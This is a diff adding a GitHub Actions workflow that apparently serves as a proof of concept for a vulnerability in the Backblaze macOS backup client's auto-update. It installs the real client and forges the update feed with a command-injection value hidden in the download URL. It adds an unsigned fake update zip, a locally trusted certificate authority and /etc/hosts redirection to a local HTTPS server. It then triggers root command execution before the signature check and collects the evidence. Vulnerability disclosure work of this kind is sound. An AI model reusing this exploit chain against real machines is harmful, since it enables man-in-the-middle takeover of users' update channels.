@@ -1,0 +1,258 @@
+name: issue5-macos-prove
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  prove:
+    runs-on: macos-15-intel
+    timeout-minutes: 30
+    steps:
+      - name: Diagnostics
+        run: |
+          sw_vers
+          uname -a
+          id
+          sudo -n id
+          cat /etc/hosts
+          grep -c 'BEGIN CERTIFICATE' /etc/ssl/cert.pem 2>&1 || true
+
+      - name: Stage genuine 10.0.4.1082 payload
+        run: |
+          set -euo pipefail
+          WORK="$RUNNER_TEMP/issue5"
+          rm -rf "$WORK"
+          mkdir -p "$WORK/pkg" "$WORK/work"
+          cd "$WORK"
+          curl -fL --retry 3 -o bzinstall-mac-10.0.4.1082.zip "https://ca000.backblaze.com/api/install_backblaze?file=bzinstall-mac-10.0.4.1082.zip"
+          shasum -a 256 bzinstall-mac-10.0.4.1082.zip | tee zip.sha256
+          unzip -q -o bzinstall-mac-10.0.4.1082.zip -d pkg
+          pkgutil --expand-full "pkg/bzdoinstall.app/Contents/Resources/modernPayload.pkg" "$WORK/expanded"
+          BZT="$(find "$WORK/expanded" -type f -name bztransmit | head -1)"
+          echo "BZT=$BZT"
+          shasum -a 256 "$BZT"
+          PAYLOAD="$(find "$WORK/expanded" -type d -name Payload | head -1)"
+          echo "PAYLOAD=$PAYLOAD"
+          sudo ditto "$PAYLOAD" /
+          sudo mkdir -p /Library/Backblaze.bzpkg/bzdata/bzupdates \
+            /Library/Backblaze.bzpkg/bzdata/bzfilelists \
+            /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit \
+            /Library/Backblaze.bzpkg/bzdata/bzbackup/bzdatacenter/bz_sent \
+            /Library/Backblaze.bzpkg/bzdata/bzbackup/bzdatacenter/bz_received \
+            /Library/Backblaze.bzpkg/bzdata/bzrestore \
+            /Library/Backblaze.bzpkg/bzupdates
+          sudo cp "$BZT" /Library/Backblaze.bzpkg/bztransmit
+          sudo chmod 755 /Library/Backblaze.bzpkg/bztransmit
+          sudo rm -f /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml
+          sudo xattr -dr com.apple.quarantine /Library/Backblaze.bzpkg 2>/dev/null || true
+          echo "--- launchd plist present? ---"
+          ls -la /Library/LaunchDaemons/com.backblaze.bzserv.plist /Applications/Backblaze.app/Contents/MacOS/bzserv 2>&1 || true
+
+      - name: A. Live public HTTPS feed fetch + unchanged feed version gate
+        run: |
+          set -uo pipefail
+          set +e
+          WORK="$RUNNER_TEMP/issue5"
+          cd "$WORK"
+          echo "=== live feed via network (public TLS cert) ==="
+          curl -sS -o live-now.xml "https://ca000.backblaze.com/api/clientversion.xml"
+          shasum -a 256 live-now.xml | tee live-now.sha256
+          echo "--- bztransmit -fetchclientversionxml (live) ---"
+          sudo -n /Library/Backblaze.bzpkg/bztransmit -fetchclientversionxml > fetch-live.log 2>&1
+          echo "fetch-live rc=$?"
+          cat fetch-live.log
+          echo "--- cache after live fetch ---"
+          sudo ls -la /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml 2>&1 || true
+          sudo shasum -a 256 /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml 2>&1 || true
+          echo "--- live feed now downloadauto (expect version gate skip: 9.2.2.898 < 10.0.4.1082) ---"
+          cd "$WORK/work"
+          sudo -n /Library/Backblaze.bzpkg/bztransmit -downloadautoupdateifappropriate > download-live.log 2>&1
+          echo "download-live rc=$?"
+          cat download-live.log
+          echo "--- marker after live download? ---"
+          sudo ls -la /Library/Backblaze.bzpkg/bzproof 2>&1 || true
+
+      - name: B. MITM feed + unsigned zip -> pre-signature shell + signature error line
+        run: |
+          set -uo pipefail
+          set +e
+          WORK="$RUNNER_TEMP/issue5"
+          cd "$WORK"
+
+          echo "=== 1. forge feed from live-now.xml ==="
+          python3 - <<'PY'
+          import pathlib, re
+          s = pathlib.Path("live-now.xml").read_text()
+          s2 = re.sub(r'(<autoupdate[^>]*\bmac_version=")[^"]*(")', r'\g<1>99.0.0.1\g<2>', s, count=1)
+          payload_attr = '%B2_HOST%/macos/computerbackup/bzinstall-mac-9.2.2.898.zip?file=x#$(cd${IFS}..;id&gt;bzproof;cd${IFS}bzupdates;ln${IFS}-s${IFS}*.zip${IFS}x#o.zip;echo${IFS}o).zip'
+          s2 = re.sub(r'(<autoupdate[^>]*\bmac_url=")[^"]*(")', lambda m: m.group(1) + payload_attr + m.group(2), s2, count=1)
+          pathlib.Path("forged-clientversion.xml").write_text(s2)
+          assert 'mac_version="99.0.0.1"' in s2
+          assert payload_attr in s2
+          print("forged feed written")
+          PY
+          shasum -a 256 forged-clientversion.xml | tee forged.sha256
+
+          echo "=== 2. make unsigned fake update zip (bzdoinstall.app) > 9999 bytes ==="
+          python3 - <<'PY'
+          import zipfile, os
+          with zipfile.ZipFile("fake-update.zip", "w", zipfile.ZIP_DEFLATED) as z:
+              z.writestr("bzdoinstall.app/Contents/MacOS/bzinstall_mate", "#!/bin/sh\nexit 0\n")
+              z.writestr("bzdoinstall.app/Contents/Info.plist", "<?xml version=\"1.0\"?><plist version=\"1.0\"><dict><key>CFBundleIdentifier</key><string>com.backblaze.bzdoinstall</string><key>CFBundleExecutable</key><string>bzinstall_mate</string></dict></plist>")
+              z.writestr("filler.bin", os.urandom(12000))
+          print("fake zip size", os.path.getsize("fake-update.zip"))
+          PY
+          shasum -a 256 fake-update.zip | tee fake-update.sha256
+
+          echo "=== 3. local CA (SAN ca000.backblaze.com + f000.backblazeb2.com) ==="
+          mkdir -p pki
+          cat > pki/ca.cnf <<'EOF'
+          [req]
+          distinguished_name = dn
+          prompt = no
+          x509_extensions = v3_ca
+          [dn]
+          CN = Issue5 Test Root CA
+          [v3_ca]
+          basicConstraints = critical,CA:TRUE
+          keyUsage = critical,keyCertSign,cRLSign
+          EOF
+          cat > pki/srv.cnf <<'EOF'
+          [req]
+          distinguished_name = dn
+          prompt = no
+          [dn]
+          CN = ca000.backblaze.com
+          [v3_req]
+          basicConstraints = CA:FALSE
+          keyUsage = digitalSignature,keyEncipherment
+          extendedKeyUsage = serverAuth
+          subjectAltName = DNS:ca000.backblaze.com,DNS:f000.backblazeb2.com
+          EOF
+          openssl req -x509 -newkey rsa:2048 -nodes -days 2 -keyout pki/ca.key -out pki/ca.crt -config pki/ca.cnf -extensions v3_ca
+          openssl req -newkey rsa:2048 -nodes -keyout pki/srv.key -out pki/srv.csr -config pki/srv.cnf
+          openssl x509 -req -in pki/srv.csr -CA pki/ca.crt -CAkey pki/ca.key -CAcreateserial -days 2 -out pki/srv.crt -extfile pki/srv.cnf -extensions v3_req
+          openssl x509 -in pki/srv.crt -noout -subject -issuer -ext subjectAltName || true
+          sudo security add-trusted-cert -d -r trustRoot -k /Library/Keychains/System.keychain pki/ca.crt
+          if [ -f /etc/ssl/cert.pem ]; then
+            sudo cp /etc/ssl/cert.pem /etc/ssl/cert.pem.before-issue5
+            sudo sh -c "cat pki/ca.crt >> /etc/ssl/cert.pem"
+          else
+            sudo mkdir -p /etc/ssl
+            sudo cp pki/ca.crt /etc/ssl/cert.pem
+          fi
+
+          echo "=== 4. local HTTPS server (feed or fake zip) ==="
+          cat > server.py <<'PY'
+          import http.server, ssl, os
+          BASE = os.path.dirname(os.path.abspath(__file__))
+          FEED = open(os.path.join(BASE, "forged-clientversion.xml"), "rb").read()
+          ZIP = open(os.path.join(BASE, "fake-update.zip"), "rb").read()
+          class H(http.server.BaseHTTPRequestHandler):
+              def _send(self):
+                  if "clientversion.xml" in self.path:
+                      data = FEED; ct = "text/xml"
+                  else:
+                      data = ZIP; ct = "application/zip"
+                  self.send_response(200)
+                  self.send_header("Content-Type", ct)
+                  self.send_header("Content-Length", str(len(data)))
+                  self.end_headers()
+                  if self.command != "HEAD":
+                      try: self.wfile.write(data)
+                      except Exception: pass
+              def do_GET(self): self._send()
+              def do_POST(self): self._send()
+              def do_HEAD(self): self._send()
+              def log_message(self, fmt, *args): print("%s %s" % (self.address_string(), fmt % args), flush=True)
+          httpd = http.server.ThreadingHTTPServer(("127.0.0.1", 443), H)
+          ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+          ctx.load_cert_chain(os.path.join(BASE, "pki/srv.crt"), os.path.join(BASE, "pki/srv.key"))
+          httpd.socket = ctx.wrap_socket(httpd.socket, server_side=True)
+          httpd.serve_forever()
+          PY
+          sudo python3 server.py > server.log 2>&1 &
+          SRVPID=$!
+          echo "server pid=$SRVPID"
+
+          echo "=== 5. hosts mapping both hosts ==="
+          echo "127.0.0.1 ca000.backblaze.com" | sudo tee -a /etc/hosts
+          echo "127.0.0.1 f000.backblazeb2.com" | sudo tee -a /etc/hosts
+          sudo dscacheutil -flushcache || true
+          sudo killall -HUP mDNSResponder || true
+          sleep 1
+          dscacheutil -q host -a name ca000.backblaze.com | head -4 || true
+          dscacheutil -q host -a name f000.backblazeb2.com | head -4 || true
+
+          echo "=== 6. fetch forged feed over MITM ==="
+          sudo rm -f /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml
+          curl -sS --max-time 15 -o curl-feed.xml "https://ca000.backblaze.com/api/clientversion.xml"
+          shasum -a 256 curl-feed.xml || true
+          cmp -s curl-feed.xml forged-clientversion.xml && echo "CURL_FEED_MATCH=YES" || echo "CURL_FEED_MATCH=NO"
+          sudo -n /Library/Backblaze.bzpkg/bztransmit -fetchclientversionxml > fetch-mitm.log 2>&1
+          echo "fetch-mitm rc=$?"
+          cat fetch-mitm.log
+          sudo ls -la /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml 2>&1 || true
+          sudo shasum -a 256 /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml 2>&1 || true
+          sudo cmp -s /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml forged-clientversion.xml && echo "CACHE_MATCH=YES" || echo "CACHE_MATCH=NO"
+
+          echo "=== 7. downloadauto with fake unsigned zip ==="
+          cd "$WORK/work"
+          sudo -n /Library/Backblaze.bzpkg/bztransmit -downloadautoupdateifappropriate > download-mitm.log 2>&1
+          echo "download-mitm rc=$?"
+          cat download-mitm.log
+          echo "--- marker ---"
+          if [ -f /Library/Backblaze.bzpkg/bzproof ]; then
+            sudo stat -f 'uid=%u gid=%g size=%z mode=%Sp' /Library/Backblaze.bzpkg/bzproof | tee marker_stat.txt
+            sudo cat /Library/Backblaze.bzpkg/bzproof | tee marker_content.txt
+            sudo shasum -a 256 /Library/Backblaze.bzpkg/bzproof | tee marker_sha256.txt
+            sudo cp /Library/Backblaze.bzpkg/bzproof "$WORK/bzproof_copy"
+          else
+            echo "NO MARKER"
+          fi
+          echo "--- bztransmit logs grep ---"
+          sudo sh -c 'for f in /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit/*.log; do echo "=== $f"; cat "$f"; done' > "$WORK/bztransmit_logs.txt" 2>&1 || true
+          grep -nE 'is not valid and/or trusted by Backblaze|using binary from|Running command|using auto-update ver|BzDittoExtract|RunCommand ditto' "$WORK/bztransmit_logs.txt" | tail -40
+          echo "--- last 60 lines bztransmit log ---"
+          tail -60 "$WORK/bztransmit_logs.txt"
+          echo "--- server log (B) ---"
+          cat server.log || true
+
+          echo "=== 8. launchctl bzserv attempt (real plist) ==="
+          sudo launchctl bootout system/com.backblaze.bzserv 2>/dev/null || true
+          sudo launchctl bootstrap system /Library/LaunchDaemons/com.backblaze.bzserv.plist 2>&1 || true
+          sleep 2
+          sudo launchctl print system/com.backblaze.bzserv 2>&1 | head -40 || true
+          ps aux | grep -E 'bzserv|bztransmit' | grep -v grep || true
+          sleep 15
+          echo "--- processes after 15s ---"
+          ps aux | grep -E 'bzserv|bztransmit' | grep -v grep || true
+          echo "--- new bz logs? ---"
+          sudo find /Library/Backblaze.bzpkg/bzdata/bzlogs /Library/Logs -maxdepth 4 -type f -mmin -2 2>/dev/null | head -40 || true
+          echo "--- bzserv log content ---"
+          sudo sh -c 'for f in /Library/Backblaze.bzpkg/bzdata/bzlogs/bzserv/*.log /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit/*.log; do [ -f "$f" ] && { echo "=== $f"; tail -40 "$f"; }; done' 2>&1 | tail -120 || true
+          echo "--- server log final ---"
+          cat "$WORK/server.log" 2>&1 || true
+          sudo pkill -f "$WORK/server.py" 2>/dev/null || kill "$SRVPID" 2>/dev/null || true
+
+      - name: Upload artifacts
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: issue5-macos-prove-evidence
+          path: |
+            ${{ runner.temp }}/issue5/*.xml
+            ${{ runner.temp }}/issue5/*.sha256
+            ${{ runner.temp }}/issue5/*.log
+            ${{ runner.temp }}/issue5/server.log
+            ${{ runner.temp }}/issue5/bztransmit_logs.txt
+            ${{ runner.temp }}/issue5/marker_stat.txt
+            ${{ runner.temp }}/issue5/marker_content.txt
+            ${{ runner.temp }}/issue5/marker_sha256.txt
+            ${{ runner.temp }}/issue5/bzproof_copy
+            ${{ runner.temp }}/issue5/fake-update.zip
+            ${{ runner.temp }}/issue5/pki/ca.crt
+            ${{ runner.temp }}/issue5/pki/srv.crt
